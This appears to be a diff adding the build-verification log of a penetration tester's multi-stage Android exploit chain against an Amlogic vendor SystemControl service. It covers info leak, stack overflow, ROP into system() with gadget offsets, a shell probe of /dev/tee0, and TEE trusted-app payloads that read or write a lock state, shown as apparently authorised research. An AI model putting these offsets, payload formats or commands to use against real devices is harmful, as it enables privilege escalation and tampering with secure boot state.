@@ -1,0 +1,409 @@
+== SSM PoC offline build verification ==
+Sat Dec 19 21:41:05 UTC 2026
+
+== tool versions ==
+Debian clang version 21.1.8 (15)
+Target: aarch64-unknown-linux-gnu
+patchelf 0.18.0
+0.9
+
+== build artifacts ==
+-rwxrwxrwx 1 pentester pentester 190228 Dec 19 21:40 build/libssmpoc-info.so
+-rwxrwxrwx 1 pentester pentester 134012 Dec 19 21:40 build/libssmpoc-leak.so
+-rwxrwxrwx 1 pentester pentester 146364 Dec 19 21:40 build/libssmpoc-overflow-canary.so
+-rwxrwxrwx 1 pentester pentester 146404 Dec 19 21:40 build/libssmpoc-overflow-lr.so
+-rwxrwxrwx 1 pentester pentester 283256 Dec 19 21:40 build/libssmpoc-probe.so
+-rwxrwxrwx 1 pentester pentester 207392 Dec 19 21:40 build/libssmpoc-rop.so
+-rwxrwxrwx 1 pentester pentester 318460 Dec 19 21:40 build/libssmpoc-tee.so
+-rwxrwxrwx 1 pentester pentester 318420 Dec 19 21:40 build/libssmpoc-teewrite.so
+-rwxrwxrwx 1 pentester pentester 155448 Dec 19 21:40 build/ssmpoc-info
+-rw-rw-rw- 1 pentester pentester 939499 Dec 19 21:40 build/ssmpoc-info-sdk34.apk
+-rwxrwxrwx 1 pentester pentester  99476 Dec 19 21:40 build/ssmpoc-leak
+-rw-rw-rw- 1 pentester pentester 935403 Dec 19 21:40 build/ssmpoc-leak-sdk34.apk
+-rwxrwxrwx 1 pentester pentester 111936 Dec 19 21:40 build/ssmpoc-overflow-canary
+-rw-rw-rw- 1 pentester pentester 939499 Dec 19 21:40 build/ssmpoc-overflow-canary-sdk34.apk
+-rwxrwxrwx 1 pentester pentester 111964 Dec 19 21:40 build/ssmpoc-overflow-lr
+-rw-rw-rw- 1 pentester pentester 939499 Dec 19 21:40 build/ssmpoc-overflow-lr-sdk34.apk
+-rwxrwxrwx 1 pentester pentester 248528 Dec 19 21:40 build/ssmpoc-probe
+-rw-rw-rw- 1 pentester pentester 968171 Dec 19 21:40 build/ssmpoc-probe-sdk34.apk
+-rwxrwxrwx 1 pentester pentester 172712 Dec 19 21:40 build/ssmpoc-rop
+-rw-rw-rw- 1 pentester pentester 951787 Dec 19 21:40 build/ssmpoc-rop-sdk34.apk
+-rwxrwxrwx 1 pentester pentester 282632 Dec 19 21:40 build/ssmpoc-tee
+-rw-rw-rw- 1 pentester pentester 972267 Dec 19 21:40 build/ssmpoc-tee-sdk34.apk
+-rwxrwxrwx 1 pentester pentester 282588 Dec 19 21:40 build/ssmpoc-teewrite
+-rw-rw-rw- 1 pentester pentester 972267 Dec 19 21:40 build/ssmpoc-teewrite-sdk34.apk
+-rw-rw-rw- 1 pentester pentester 955883 Dec 19 21:40 build/ssmpoc-visual-sdk34.apk
+
+== ELF type ==
+build/libssmpoc-info.so:            ELF 32-bit LSB shared object, ARM, EABI5 version 1 (SYSV), dynamically linked, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=cec68d54ba67b5f8c5d2adf16e2b71e505d2868d, with debug_info, not stripped
+build/libssmpoc-leak.so:            ELF 32-bit LSB shared object, ARM, EABI5 version 1 (SYSV), dynamically linked, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=d1bffd28492f6be9040d7bec73c8ac942bf3053f, with debug_info, not stripped
+build/libssmpoc-overflow-canary.so: ELF 32-bit LSB shared object, ARM, EABI5 version 1 (SYSV), dynamically linked, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=f54a40ece2058f9b1c425ed412b0e9169031546a, with debug_info, not stripped
+build/libssmpoc-overflow-lr.so:     ELF 32-bit LSB shared object, ARM, EABI5 version 1 (SYSV), dynamically linked, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=c260d160f11fc103dc3c4a9fd5e36b780a668d92, with debug_info, not stripped
+build/libssmpoc-probe.so:           ELF 32-bit LSB shared object, ARM, EABI5 version 1 (SYSV), dynamically linked, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=4884c4361ee6d104f00c59226c9f12c9d57728c4, with debug_info, not stripped
+build/libssmpoc-rop.so:             ELF 32-bit LSB shared object, ARM, EABI5 version 1 (SYSV), dynamically linked, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=1203b5541e36b70d06907abd0eb4bf07fafff112, with debug_info, not stripped
+build/libssmpoc-tee.so:             ELF 32-bit LSB shared object, ARM, EABI5 version 1 (SYSV), dynamically linked, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=aae495657e3febcfd4c57c6c226d5d9d8a381d3d, with debug_info, not stripped
+build/libssmpoc-teewrite.so:        ELF 32-bit LSB shared object, ARM, EABI5 version 1 (SYSV), dynamically linked, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=fc41359551691287d9dcdfe9d98111de9073577d, with debug_info, not stripped
+build/ssmpoc-info:            ELF 32-bit LSB pie executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /system/bin/linker, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=449ddb2292b58fc6fe412543b720791684f04b46, with debug_info, not stripped
+build/ssmpoc-leak:            ELF 32-bit LSB pie executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /system/bin/linker, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=533454a6641ab4430b30ec4b4fe83f0daef7bd8e, with debug_info, not stripped
+build/ssmpoc-overflow-canary: ELF 32-bit LSB pie executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /system/bin/linker, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=23ec49260310d43d8b9f41523240ce4d0a28c5f7, with debug_info, not stripped
+build/ssmpoc-overflow-lr:     ELF 32-bit LSB pie executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /system/bin/linker, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=3cc99a6d15b69a43e67fb4f1ad2792ddaba60782, with debug_info, not stripped
+build/ssmpoc-rop:             ELF 32-bit LSB pie executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /system/bin/linker, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=4ac1cf62a5c38107d206edc3139a9f895a79c68a, with debug_info, not stripped
+build/ssmpoc-probe:           ELF 32-bit LSB pie executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /system/bin/linker, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=9ed7391aa08d38d688f9c027d83b103f653a46de, with debug_info, not stripped
+build/ssmpoc-tee:             ELF 32-bit LSB pie executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /system/bin/linker, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=20c361af51ba218763484a589154132f15ed9f37, with debug_info, not stripped
+build/ssmpoc-teewrite:        ELF 32-bit LSB pie executable, ARM, EABI5 version 1 (SYSV), dynamically linked, interpreter /system/bin/linker, for Android 34, built by NDK r27c (12479018), BuildID[sha1]=dca2d449a553355ff1b3bc91f4e54c7bf310efcf, with debug_info, not stripped
+
+== JNI symbol (must be Java_com_f01_poc_MainActivity_runPoc) ==
+info                         000032e4 T Java_com_f01_poc_MainActivity_runPoc
+leak                         00003410 T Java_com_f01_poc_MainActivity_runPoc
+overflow-canary              00003e50 T Java_com_f01_poc_MainActivity_runPoc
+overflow-lr                  00003e3c T Java_com_f01_poc_MainActivity_runPoc
+rop                          000048e4 T Java_com_f01_poc_MainActivity_runPoc
+probe                        00005b88 T Java_com_f01_poc_MainActivity_runPoc
+tee                          00006660 T Java_com_f01_poc_MainActivity_runPoc
+teewrite                     00006720 T Java_com_f01_poc_MainActivity_runPoc
+
+== HIDL undefined symbols (V1.1::ISystemControl::getService) ==
+         U _ZN6vendor7amlogic8hardware13systemcontrol4V1_114ISystemControl10getServiceERKNSt3__112basic_stringIcNS5_11char_traitsIcEENS5_9allocatorIcEEEEb
+
+== DT_NEEDED of libssmpoc-leak.so ==
+ 0x00000001 (NEEDED)                     Shared library: [libsysctl_v11.so]
+ 0x00000001 (NEEDED)                     Shared library: [libsysctl_v10.so]
+ 0x00000001 (NEEDED)                     Shared library: [libhidlbase.so]
+ 0x00000001 (NEEDED)                     Shared library: [libc++.so]
+ 0x00000001 (NEEDED)                     Shared library: [libutils.so]
+ 0x00000001 (NEEDED)                     Shared library: [libcutils.so]
+ 0x00000001 (NEEDED)                     Shared library: [libbase.so]
+ 0x00000001 (NEEDED)                     Shared library: [libvndksupport.so]
+ 0x00000001 (NEEDED)                     Shared library: [liblog.so]
+ 0x00000001 (NEEDED)                     Shared library: [libdl.so]
+ 0x00000001 (NEEDED)                     Shared library: [libm.so]
+ 0x00000001 (NEEDED)                     Shared library: [libc.so]
+
+== patched vendor interface libraries ==
+ 0x00000001 (NEEDED)                     Shared library: [libsysctl_v10.so]
+ 0x00000001 (NEEDED)                     Shared library: [libhidlbase.so]
+ 0x00000001 (NEEDED)                     Shared library: [liblog.so]
+ 0x00000001 (NEEDED)                     Shared library: [libutils.so]
+ 0x00000001 (NEEDED)                     Shared library: [libcutils.so]
+ 0x00000001 (NEEDED)                     Shared library: [libc++.so]
+ 0x00000001 (NEEDED)                     Shared library: [libc.so]
+ 0x00000001 (NEEDED)                     Shared library: [libm.so]
+ 0x00000001 (NEEDED)                     Shared library: [libdl.so]
+ 0x0000000e (SONAME)                     Library soname: [libsysctl_v11.so]
+ 0x0000000e (SONAME)                     Library soname: [libsysctl_v10.so]
+
+== V1.1 SSM exports ==
+00049480 T _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl16sysSSMReadNTypesEiii
+000494b0 T _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl17sysSSMWriteNTypesEiiii
+
+== vtable slot resolution (offline APS2 decode) ==
+reloc_count: 2322
+decoded: 2322 pos: 3928 of 3928
+vtable: 0x79844 1384
+  33  0x0798c8    2    969  0x00047401 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl9readSysfsERKN7android8hardware11hidl_stringENSt3__18functionIFvNS2_4V1_06ResultES9_EEE
+  35  0x0798d0    2    819  0x000474c5 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl13writeSysfsBinERKN7android8hardware11hidl_stringERKNS6_10hidl_arrayIiLj4096EJEEEi
+  46  0x0798fc    2    793  0x000477e1 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl10getBootEnvERKN7android8hardware11hidl_stringENSt3__18functionIFvNS2_4V1_06ResultES9_EEE
+ 184  0x079b24    2    902  0x00049481 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl16sysSSMReadNTypesEiii
+ 185  0x079b28    2   1001  0x000494b1 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl17sysSSMWriteNTypesEiiii
+ 306  0x079d0c    2    891  0x0004abc9 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl12readSysfsOriERKN7android8hardware11hidl_stringENSt3__18functionIFvNS2_4V1_06ResultES9_EEE
+symbol-slot= 35 runtime-slot= 32 val=0x0474c5 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl13writeSysfsBinERKN7android8hardware11hidl_stringERKNS6_10hidl_arrayIiLj4096EJEEEi
+symbol-slot= 46 runtime-slot= 43 val=0x0477e1 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl10getBootEnvERKN7android8hardware11hidl_stringENSt3__18functionIFvNS2_4V1_06ResultES9_EEE
+symbol-slot=184 runtime-slot=181 val=0x049481 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl16sysSSMReadNTypesEiii
+symbol-slot=185 runtime-slot=182 val=0x0494b1 _ZN6vendor7amlogic8hardware13systemcontrol4V1_117BpHwSystemControl17sysSSMWriteNTypesEiiii
+
+== stage-3 ROP artifact checks ==
+SSM_ROP_PAYLOAD daemon_base=0x%08x app_base=0x%08x canary=0x%08x N=%d cmd_len=%d pop8=0x%08x call=0x%08x system_plt=0x%08x cmd="%s"
+echo ROP_PROOF_OK > /mnt/vendor/param/pq/ssm_rop_proof
+(payload builder folded offsets relative to leaked lr_clean = pie_base+0x2ed1a:
+ pop8 = lr_clean+0x418b -> pie_base+0x32ea5; call = lr_clean-0x17b5 -> pie_base+0x2d565;
+ system@plt = lr_clean+0x2f046 -> pie_base+0x5dd60)
+
+== stage-4 probe artifact checks ==
+P=/mnt/vendor/param/pq; T=$P/tee_probe; M=$P/ssm_rop_proof_s4; : > $T; : > $M; S="SECTION probe start
+ROP_PROOF_OK
+S="$S$( echo SECTION tee0 open tests; ( : <>/dev/tee0 ) 2>&1; echo tee_open_rw_rc=$?; ( : >/dev/tee0 ) 2>&1; echo tee_open_w_rc=$?; ( : < /dev/tee0 ) 2>&1; echo tee_open_r_rc=$? )
+SSM_TEE_PROBE_BEGIN transport_ok=%d result=%d got=%d size=%d
+echo "$S" > $T; echo ROP_PROOF_OK > $M
+tee_open_rw_rc=0
+embedded stage-4 command len: 954 | contains '>>': False | single-write echo builtin: True | printf present: False | toybox id/ls/dd present: False | fresh marker ssm_rop_proof_s4: True
+command start: P=/mnt/vendor/param/pq; T=$P/tee_probe; M=$P/ssm_rop_proof_s4; : > $T; : > $M; S="SECTION probe star
+command tail :  2>&1; echo blk_frp_open_rc=$? )
+";
+S="$S$( echo SECTION probe end )
+";
+echo "$S" > $T; echo ROP_PROOF_OK > $M
+(N = 0x50 + 954-char command + NUL, rounded to 4 = 1036 = 0x40c bytes; static_assert <= 4096)
+
+== stage-5/6 TEE AVB TA payload checks (read + write modes) ==
+mode=read  base=0x0a080000 canary=0x57acf51e cpp_len=2536 ref_len=2536 match=True
+mode=read  base=0x10000000 canary=0xeed7f7bd cpp_len=2536 ref_len=2536 match=True
+mode=read  base=0x7f123000 canary=0x12345678 cpp_len=2536 ref_len=2536 match=True
+mode=read  base=0xb6a00000 canary=0xdeadbeef cpp_len=2536 ref_len=2536 match=True
+mode=write base=0x0a080000 canary=0x57acf51e cpp_len=2536 ref_len=2536 match=True
+mode=write base=0x10000000 canary=0xeed7f7bd cpp_len=2536 ref_len=2536 match=True
+mode=write base=0x7f123000 canary=0x12345678 cpp_len=2536 ref_len=2536 match=True
+mode=write base=0xb6a00000 canary=0xdeadbeef cpp_len=2536 ref_len=2536 match=True
+layout file entries=634 words=634 layout_match=True
+emulate write: func=3 attr=1 a0=0 session=0x1234 tee_result=00000000 fault_pc=0x41414140 match=True
+emulate read : func=2 attr=2 tee_result=01000000 fault_pc=0x41414140 match=True
+STAGE5 PAYLOAD PARITY: PASS
+/mnt/vendor/param/pq/tee_result
+SSM_TEE_RESULT_A source=%s transport_ok=%d result=%d got=%d len=%d raw=%s state=%s
+/mnt/vendor/param/pq/tee_result
+SSM_TEE6_NOTE tee_result=params[0].a after WRITE INVOKE (VALUE_INPUT 0); confirm lock state=1 with the stage-5 READ build
+SSM_TEE_RESULT_A source=%s transport_ok=%d result=%d got=%d len=%d raw=%s state=%s
+write_lock_state
+unicorn stage5 read lock_state=1: memcpy=10 open=2 ioctl=3 write=[(8, 268957792, 4, b'\x01\x00\x00\x00')] fault=(1094795584, 1094795584, 21) chk_fail=False
+  read INVOKE func=2 attr=2 a0=0xffffffff session=0x1234
+unicorn stage6 write: memcpy=10 open=2 ioctl=3 INVOKE func=3 attr=1 a0=0 write=[(8, 268957792, 4, b'\x00\x00\x00\x00')] fault=(1094795584, 1094795584, 21) chk_fail=False
+
+== native teardown fix (sp.release(): no decStrong on a live sp) ==
+decStrong PLT stub=0x4aa0 call_sites=3 ['0x3628', '0x3c68', '0x4850']
+inline destructor sites are null-guarded: release() stores 0 to the sp slot
+(observed: str 0,[sp,#836] for svc_sp and str 0,[sp,#96] for loop svc2_sp).
+
+== APK verification ==
+--- build/ssmpoc-info-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.info' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1964)
+   classes.dex (1712)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (190228)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+--- build/ssmpoc-leak-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.leak' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1964)
+   classes.dex (1712)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (134012)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+--- build/ssmpoc-overflow-canary-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.overflow.canary' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1996)
+   classes.dex (1712)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (146364)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+--- build/ssmpoc-overflow-lr-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.overflow.lr' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1980)
+   classes.dex (1712)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (146404)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+--- build/ssmpoc-probe-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.probe' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1972)
+   classes.dex (4368)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (283256)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+--- build/ssmpoc-rop-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.rop' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1964)
+   classes.dex (1712)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (207392)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+--- build/ssmpoc-tee-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.tee' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1964)
+   classes.dex (1712)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (318460)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+--- build/ssmpoc-teewrite-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.teewrite' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1984)
+   classes.dex (1712)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (318420)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+--- build/ssmpoc-visual-sdk34.apk
+Signer #1 certificate DN: CN=Android Debug, O=Android, C=US
+Signer #1 certificate SHA-256 digest: e29ea9af8543f5d251e7058856a9485a4a723c4be555feeffb07777d400b8f1e
+Signer #1 certificate SHA-1 digest: c9f5843b3e9a04e07aef6e4ca49b0b1064d28aad
+Signer #1 certificate MD5 digest: 5a7599e52ccfd2a685943e4bc9bcbb3a
+package: name='com.ssmpoc.visual' versionCode='1' versionName='1.0' platformBuildVersionName='14' platformBuildVersionCode='34' compileSdkVersion='34' compileSdkVersionCodename='14'
+sdkVersion:'30'
+targetSdkVersion:'34'
+launchable-activity: name='com.f01.poc.MainActivity'  label='' icon=''
+   AndroidManifest.xml (1960)
+   classes.dex (4368)
+   lib/armeabi-v7a/libbase.so (175372)
+   lib/armeabi-v7a/libf01poc.so (207392)
+   lib/armeabi-v7a/libutils.so (80016)
+   lib/armeabi-v7a/libhidlbase.so (475756)
+   lib/armeabi-v7a/liblog.so (42724)
+   lib/armeabi-v7a/libcutils.so (64192)
+   lib/armeabi-v7a/libsysctl_v10.so (896649)
+   lib/armeabi-v7a/libvndksupport.so (4320)
+   lib/armeabi-v7a/libdl_android.so (1764)
+   lib/armeabi-v7a/libc++.so (492288)
+   lib/armeabi-v7a/libsysctl_v11.so (810297)
+
+== embedded native library hashes (APK libf01poc.so vs build libssmpoc-variant.so) ==
+info             apk_lib_sha256=437406a5913d5bce matches_build=True classes_dex=1712
+leak             apk_lib_sha256=de2afae64c49b5dc matches_build=True classes_dex=1712
+overflow-canary  apk_lib_sha256=e13d6f8bf3f55ae4 matches_build=True classes_dex=1712
+overflow-lr      apk_lib_sha256=5cd2f6d2f459f000 matches_build=True classes_dex=1712
+probe            apk_lib_sha256=fb03a46f9a264d6c matches_build=True classes_dex=4368
+rop              apk_lib_sha256=a905d338225eca47 matches_build=True classes_dex=1712
+tee              apk_lib_sha256=f32ef68965d3c6a1 matches_build=True classes_dex=1712
+teewrite         apk_lib_sha256=071a7d53cabf94cd matches_build=True classes_dex=1712
+visual           apk_lib_sha256=a905d338225eca47 matches_build=True classes_dex=4368
+
+== visual APK (on-screen UI) checks ==
+(SSM_ROP_MARKER ok=1)
+=FIX APPLIED SUCCESSFULLY
+FAILED
+ROP_PROOF_OK
+SSM ROP PoC
+SSM_ROP_MARKER
+215de93c78393d63cb861db992794f0f5fe2e4284129b311678c643c01eec4b0  build/apk_visual/dex/classes.dex
+b173bfd015e9f5b7771febb36a2f617d3d8d2f32af487c1228767ef90b571d2f  build/ssmpoc-visual-sdk34.apk
+build/ssmpoc-visual-sdk34.apk embedded classes.dex matches build/apk_visual/dex/classes.dex: True sha256: 215de93c78393d63
+build/ssmpoc-probe-sdk34.apk embedded classes.dex matches build/apk_visual/dex/classes.dex: True sha256: 215de93c78393d63
+
+== classes.dex matches poc_f01 original ==
+f15fd7c0fd8b1c635a6f6bde96751a0e739910692dabcf97d658b336f078d6bb  libs/classes.dex
+f15fd7c0fd8b1c635a6f6bde96751a0e739910692dabcf97d658b336f078d6bb (poc_f01 classes.dex)
+
+== SHA256SUMS ==
+5a797cae5994a6c0d45f96d73830e8d0a581c4b77020f77f9bc0dd5ffe0157d6  build/ssmpoc-info-sdk34.apk
+c32c56405ae20207d912637c4732cc154872f66b77b184f3d2d9fa08c5988b3c  build/ssmpoc-leak-sdk34.apk
